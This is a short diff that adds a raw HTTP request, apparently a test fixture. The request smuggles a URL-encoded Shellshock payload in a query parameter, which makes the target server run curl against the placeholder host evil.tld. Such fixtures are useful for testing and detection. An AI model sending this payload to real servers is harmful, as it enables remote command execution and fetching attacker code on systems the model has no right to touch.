@@ -1,0 +1,4 @@
+GET /a?url=()%20{%20:;};%20curl%20http://evil.tld/x HTTP/1.1
+Host: demo.example.com
+Connection: close
+
